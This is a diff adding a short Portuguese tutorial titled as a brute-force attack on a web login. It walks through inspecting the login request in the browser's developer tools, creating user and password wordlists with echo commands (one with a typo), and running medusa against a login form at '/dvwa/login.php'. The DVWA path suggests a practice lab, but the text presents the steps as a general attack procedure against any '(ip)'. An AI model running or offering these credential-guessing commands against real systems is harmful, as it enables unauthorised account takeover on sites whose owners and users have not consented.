@@ -1,0 +1,23 @@
+Ataque de Força Bruta em Login Web
+Passo 01: Abrir o Modo de Desenvolvedor 
+Depende de qual teclado você estiver utilizando, mas no meu caso é Fn+ F12. se seu teclado não tem o Fn, clique somente em F12
+
+Passo 02: Descobrir Parâmetros de Login 
+Clique em Network e tente fazer login, quando você tentar fazer login ira aparecer o registro de como o site envia esses dados para fazer a verificação de login. você consegue clicar nelas e verificar os parâmetros que envia para o backend, em Request
+
+Passo 03: criação do Wordlists
+Para inicializar o ataque precisamos criar o Wordlists, que serão campos de senhas e usuários comuns. para isso criamos dois arquivos: um para usuários comuns e outro para senhas comuns.
+
+Utilizando estes dois comandos conseguimos oque queremos:
+echo -e 'user\mnsfadmin\nadmin\nroot' > users.txt  
+echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt
+
+Passo 04: Ataque
+com os arquivos já criados e configurados podemos iniciar o ataque. utilizando este comando ira fazer o ataque:
+medusa -h (ip) -U users.txt -P pass.txt -M  http \
+-m PAGE:'/dvwa/login.php' \
+-m FORM: 'username=^USER^&password=^PASS^&Login=Login' \
+-m 'FAIL=Login failed' -t 6
+
+Passo 05: Verificação
+após conseguir os dados corretos, tente novamente o login na pagina
